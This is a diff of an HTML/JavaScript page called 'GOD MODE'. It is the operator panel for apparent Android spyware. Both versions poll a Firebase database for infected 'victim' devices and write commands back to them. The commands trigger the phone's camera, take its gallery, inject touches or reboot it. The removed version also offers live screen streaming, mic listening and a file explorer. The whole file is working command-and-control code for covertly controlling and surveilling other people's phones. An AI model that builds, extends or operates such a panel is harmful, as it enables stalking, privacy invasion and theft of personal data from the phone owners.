@@ -3,198 +3,77 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>GOD MODE | Command Center</title>
-    <script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+    <title>GOD MODE - Control Center</title>
+    <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
     <style>
-        :root { --main-bg: #0a0a0a; --accent: #ff003c; --panel-bg: #151515; --text: #e0e0e0; }
-        body { background: var(--main-bg); color: var(--text); font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; margin: 0; overflow-x: hidden; }
-        .sidebar { width: 250px; height: 100vh; background: var(--panel-bg); position: fixed; left: 0; top: 0; border-right: 2px solid var(--accent); transition: 0.3s; z-index: 100; }
-        .main-content { margin-left: 250px; padding: 20px; transition: 0.3s; }
-        .logo { padding: 20px; font-size: 24px; font-weight: bold; color: var(--accent); text-align: center; text-transform: uppercase; letter-spacing: 2px; border-bottom: 1px solid #333; }
-        .nav-item { padding: 15px 25px; cursor: pointer; transition: 0.2s; border-left: 4px solid transparent; display: flex; align-items: center; gap: 15px; }
-        .nav-item:hover, .nav-item.active { background: #222; border-left: 4px solid var(--accent); color: var(--accent); }
-        .tab-content { display: none; animation: fadeIn 0.5s ease; }
-        .tab-content.active { display: block; }
-        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
-        .card { background: var(--panel-bg); border: 1px solid #333; border-radius: 10px; padding: 20px; margin-bottom: 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.5); }
-        .grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(300px, 1fr)); gap: 20px; }
-        .btn { background: var(--accent); color: white; border: none; padding: 10px 20px; border-radius: 5px; cursor: pointer; font-weight: bold; transition: 0.3s; }
-        .btn:hover { background: #c40030; transform: scale(1.05); }
-        .victim-list { list-style: none; padding: 0; }
-        .victim-item { background: #222; padding: 15px; margin-bottom: 10px; border-radius: 8px; display: flex; justify-content: space-between; align-items: center; border-left: 4px solid var(--accent); }
-        .live-view { width: 100%; height: 400px; background: #000; border-radius: 10px; display: flex; align-items: center; justify-content: center; border: 2px solid var(--accent); position: relative; }
-        .remote-touch { width: 300px; height: 500px; background: #222; border: 3px solid #444; border-radius: 30px; position: relative; margin: auto; cursor: crosshair; }
-        .touch-point { position: absolute; width: 10px; height: 10px; background: var(--accent); border-radius: 50%; pointer-events: none; }
-        input, select { background: #222; color: white; border: 1px solid #444; padding: 10px; border-radius: 5px; width: 100%; margin-bottom: 10px; }
-        .status-online { color: #00ff00; font-size: 12px; }
-        .status-offline { color: #ff0000; font-size: 12px; }
-        @media (max-width: 768px) { .sidebar { width: 60px; } .nav-item span { display: none; } .main-content { margin-left: 60px; } }
+        body { background: #0f0f0f; color: #00ff00; font-family: 'Courier New', monospace; text-align: center; margin: 0; padding: 20px; }
+        .container { max-width: 800px; margin: auto; border: 2px solid #00ff00; padding: 20px; border-radius: 15px; box-shadow: 0 0 20px #00ff00; }
+        h1 { text-transform: uppercase; letter-spacing: 5px; text-shadow: 0 0 10px #00ff00; }
+        .device-card { background: #1a1a1a; border: 1px solid #333; padding: 15px; margin: 10px; border-radius: 10px; display: inline-block; width: 90%; }
+        .status-online { color: #00ff00; font-weight: bold; }
+        .btn-group { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 20px; }
+        button { background: #00ff00; color: #000; border: none; padding: 15px; font-weight: bold; cursor: pointer; border-radius: 5px; transition: 0.3s; text-transform: uppercase; }
+        button:hover { background: #fff; box-shadow: 0 0 15px #fff; }
+        .log-box { background: #000; color: #00ff00; padding: 10px; height: 150px; overflow-y: auto; text-align: left; font-size: 12px; border: 1px solid #333; margin-top: 20px; }
     </style>
 </head>
 <body>
-
-<div class="sidebar">
-    <div class="logo">GOD MODE</div>
-    <div class="nav-item active" onclick="openTab('monitor')"><i class="fas fa-desktop"></i> <span>Live Monitor</span></div>
-    <div class="nav-item" onclick="openTab('touch')"><i class="fas fa-hand-pointer"></i> <span>Touch Control</span></div>
-    <div class="nav-item" onclick="openTab('camera')"><i class="fas fa-camera"></i> <span>Camera/Mic</span></div>
-    <div class="nav-item" onclick="openTab('gallery')"><i class="fas fa-images"></i> <span>Gallery</span></div>
-    <div class="nav-item" onclick="openTab('files')"><i class="fas fa-folder"></i> <span>File Manager</span></div>
-</div>
-
-<div class="main-content">
-    <!-- MONITOR TAB -->
-    <div id="monitor" class="tab-content active">
-        <div class="grid">
-            <div class="card">
-                <h3><i class="fas fa-users"></i> Target Devices</h3>
-                <ul class="victim-list" id="victimList">
-                    <li class="victim-item">
-                        <div><strong>Samsung S21</strong> <br><span class="status-online">● Online</span></div>
-                        <button class="btn" onclick="selectTarget('Samsung S21')">Connect</button>
-                    </li>
-                </ul>
-            </div>
-            <div class="card">
-                <h3><i class="fas fa-chart-line"></i> Traffic Stats</h3>
-                <canvas id="statsChart"></canvas>
-            </div>
-        </div>
-        <div class="card">
-            <h3><i class="fas fa-tv"></i> Live Screen Stream</h3>
-            <div class="live-view" id="screenStream">
-                <p style="color:#666;">Select a target to start streaming...</p>
-            </div>
-        </div>
+    <div class="container">
+        <h1><i class="fas fa-skull"></i> GOD MODE <i class="fas fa-skull"></i></h1>
+        <div id="devices">Loading devices...</div>
+        <div class="log-box" id="logs">System Logs: Waiting for connection...</div>
     </div>
 
-    <!-- TOUCH TAB -->
-    <div id="touch" class="tab-content">
-        <div class="card" style="text-align: center;">
-            <h3><i class="fas fa-mouse-pointer"></i> Remote Touch Pad</h3>
-            <p>Click on the device to send touch coordinates</p>
-            <div class="remote-touch" id="touchPad" onclick="sendTouch(event)"></div>
-            <div style="margin-top: 20px;">
-                <button class="btn" onclick="sendCommand('home')">Home</button>
-                <button class="btn" onclick="sendCommand('back')">Back</button>
-                <button class="btn" onclick="sendCommand('recent')">Recent</button>
-            </div>
-        </div>
-    </div>
+    <script>
+        const FIREBASE_URL = "https://money-ef78c-default-rtdb.firebaseio.com/devices";
 
-    <!-- CAMERA TAB -->
-    <div id="camera" class="tab-content">
-        <div class="grid">
-            <div class="card">
-                <h3><i class="fas fa-camera"></i> Remote Camera</h3>
-                <div class="live-view" style="height:300px;" id="camView">
-                    <p>Camera Feed Offline</p>
-                </div>
-                <div style="margin-top:15px; display:flex; gap:10px;">
-                    <button class="btn" onclick="capturePhoto()">Take Photo</button>
-                    <button class="btn" onclick="startVideo()">Start Video</button>
-                </div>
-            </div>
-            <div class="card">
-                <h3><i class="fas fa-microphone"></i> Live Mic Audio</h3>
-                <div style="background:#222; padding:20px; border-radius:10px; text-align:center;">
-                    <i class="fas fa-volume-up" style="font-size:40px; color:var(--accent);"></i>
-                    <p>Audio Stream Ready</p>
-                    <button class="btn" onclick="toggleMic()">Start Listening</button>
-                </div>
-            </div>
-        </div>
-    </div>
+        async function fetchDevices() {
+            try {
+                const res = await fetch(`${FIREBASE_URL}.json`);
+                const data = await res.json();
+                const container = document.getElementById('devices');
+                container.innerHTML = '';
 
-    <!-- GALLERY TAB -->
-    <div id="gallery" class="tab-content">
-        <div class="card">
-            <h3><i class="fas fa-images"></i> Remote Gallery</h3>
-            <div class="grid" id="galleryGrid" style="grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));">
-                <div style="height:150px; background:#333; border-radius:10px; display:flex; align-items:center; justify-content:center;">No Images</div>
-            </div>
-            <button class="btn" style="margin-top:20px;" onclick="refreshGallery()">Refresh Gallery</button>
-        </div>
-    </div>
+                for (let id in data) {
+                    const device = data[id];
+                    container.innerHTML += `
+                        <div class="device-card">
+                            <h3>Device ID: ${id}</h3>
+                            <p>Status: <span class="status-online">${device.status}</span></p>
+                            <p>Last Seen: ${device.last_seen}</p>
+                            <div class="btn-group">
+                                <button onclick="sendCommand('${id}', 'camera')"><i class="fas fa-camera"></i> Camera</button>
+                                <button onclick="sendCommand('${id}', 'gallery')"><i class="fas fa-images"></i> Gallery</button>
+                                <button onclick="sendCommand('${id}', 'touch')"><i class="fas fa-hand-pointer"></i> Touch</button>
+                                <button onclick="sendCommand('${id}', 'reboot')"><i class="fas fa-redo"></i> Reboot</button>
+                            </div>
+                        </div>`;
+                }
+            } catch (e) { console.error("Error:", e); }
+        }
 
-    <!-- FILES TAB -->
-    <div id="files" class="tab-content">
-        <div class="card">
-            <h3><i class="fas fa-folder"></i> File Explorer</h3>
-            <input type="text" placeholder="/sdcard/Download/..." id="filePath">
-            <button class="btn" onclick="exploreFiles()">Explore</button>
-            <div id="fileList" style="margin-top:20px; background:#222; padding:15px; border-radius:10px;">
-                /sdcard/ (Empty)
-            </div>
-        </div>
-    </div>
-</div>
-
-<script>
-    const FIREBASE_URL = "https://money-ef78c-default-rtdb.firebaseio.com/";
-
-    function openTab(tabId) {
-        document.querySelectorAll('.tab-content').forEach(tab => tab.classList.remove('active'));
-        document.querySelectorAll('.nav-item').forEach(nav => nav.classList.remove('active'));
-        document.getElementById(tabId).classList.add('active');
-        event.currentTarget.classList.add('active');
-    }
-
-    function selectTarget(name) {
-        alert("Connecting to " + name + "...");
-        document.getElementById('screenStream').innerHTML = `<p style="color:var(--accent)">Streaming live from ${name}...</p>`;
-    }
-
-    function sendTouch(e) {
-        const rect = document.getElementById('touchPad').getBoundingClientRect();
-        const x = e.clientX - rect.left;
-        const y = e.clientY - rect.top;
-        
-        const dot = document.createElement('div');
-        dot.className = 'touch-point';
-        dot.style.left = x + 'px';
-        dot.style.top = y + 'px';
-        document.getElementById('touchPad').appendChild(dot);
-        setTimeout(() => dot.remove(), 500);
-
-        fetch(`${FIREBASE_URL}commands/touch.json`, {
-            method: 'PUT',
-            body: JSON.stringify({ x: x, y: y, time: Date.now() })
-        });
-    }
-
-    function sendCommand(cmd) {
-        fetch(`${FIREBASE_URL}commands/system.json`, {
-            method: 'PUT',
-            body: JSON.stringify({ action: cmd, time: Date.now() })
-        });
-    }
-
-    // Chart initialization
-    const ctx = document.getElementById('statsChart').getContext('2d');
-    new Chart(ctx, {
-        type: 'line',
-        data: { labels: ['1s', '2s', '3s', '4s', '5s'], datasets: [{ label: 'Data Flow', data: [12, 19, 3, 5, 2], borderColor: '#ff003c', tension: 0.4 }] },
-        options: { scales: { y: { display: false }, x: { ticks: { color: '#666' } } }, plugins: { legend: { display: false } } }
-    });
-
-    // Auto update victim list from Firebase
-    async function updateVictims() {
-        try {
-            const res = await fetch(`${FIREBASE_URL}devices.json`);
-            const data = await res.json();
-            const list = document.getElementById('victimList');
-            list.innerHTML = '';
-            for (let id in data) {
-                list.innerHTML += `<li class="victim-item"><div><strong>${data[id].name}</strong> <br><span class="status-online">● Online</span></div><button class="btn" onclick="selectTarget('${data[id].name}')">Connect</button></li>`;
+        async function sendCommand(deviceId, cmd) {
+            addLog(`Sending ${cmd} to ${deviceId}...`);
+            try {
+                await fetch(`${FIREBASE_URL}/${deviceId}/command.json`, {
+                    method: 'PUT',
+                    body: JSON.stringify(cmd)
+                });
+                Swal.fire({ title: 'Command Sent!', text: `Executing ${cmd}...`, icon: 'success', background: '#1a1a1a', color: '#00ff00' });
+            } catch (e) {
+                addLog("Failed to send command!");
             }
-        } catch (e) {}
-    }
-    setInterval(updateVictims, 5000);
-    updateVictims();
+        }
 
-</script>
+        function addLog(msg) {
+            const logs = document.getElementById('logs');
+            logs.innerHTML += `<br>[${new Date().toLocaleTimeString()}] ${msg}`;
+            logs.scrollTop = logs.scrollHeight;
+        }
 
+        setInterval(fetchDevices, 5000);
+        fetchDevices();
+    </script>
 </body>
 </html>
